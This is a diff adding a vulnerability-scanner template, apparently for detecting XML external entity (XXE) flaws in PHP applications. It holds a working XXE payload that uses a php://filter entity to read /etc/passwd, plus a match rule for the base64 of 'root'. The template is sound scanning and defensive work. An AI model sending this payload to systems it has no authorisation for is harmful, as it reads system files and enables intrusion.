@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-go-2205
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /xml
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8"?>
+      <!DOCTYPE foo [
+        <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+      ]>
+      <root><data>&xxe;</data></root>
+    AdditionalParams: ""
+    Remark: 提交带外部实体的 XML，检查实体是否被解析并回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: cm9vdA
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - xxe
+  - encoding-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XXE - 编码绕过
+    Description: |-
+      XXE PHP filter 编码
+      提交声明了外部实体 `&xxe;` 的 XML，响应出现被引用内容特征 `cm9vdA`，说明解析器允许外部实体（XXE）。
+      【副作用】外部实体指向的是 `php://filter/convert.base64-encode/resource=/etc/passwd`——示例里是本地文件/回环地址，只做读取与探测；若指向攻击者域名则等同于一次出网请求，请按授权范围使用。
+      解析器禁用外部实体（默认安全配置）时不命中；端点按示例写死，需按实际调整。
+      本模版由 Go 热加载 POC 迁移而来（2026-09-20）：同一批检测逻辑改用 yaml 引擎实现，加载与执行都不再经过 yaegi 解释器。
+    Solution: 禁用外部实体
+    AffectedProducts: 解析外部 XML 的应用（示例端点 /xml）
+  en:
+    Name: XXE - Encoding Bypass
+    Description: |-
+      XXE PHP filter encoding
+      Submit an XML declaring the external entity `&xxe;`; if the response contains the referenced content signature `cm9vdA`, the parser allows external entities (XXE).
+      [Side effects] The external entity points to `php://filter/convert.base64-encode/resource=/etc/passwd` — in the examples this is a local file/loopback address used only for reading and probing; if it points to an attacker-controlled domain it is equivalent to an outbound request, so use it only within the authorized scope.
+      No match when the parser disables external entities (the default secure configuration); the endpoint is hardcoded as an example and must be adjusted to the actual setup.
+      Migrated from Go hot-load POC (2026-09-20): the same batch of detection logic is now implemented with the yaml engine, and loading and execution no longer go through the yaegi interpreter.
+    Solution: Disable external entities
+    AffectedProducts: Applications parsing external XML (example endpoint /xml)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://owasp.org/www-community/vulnerabilities/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
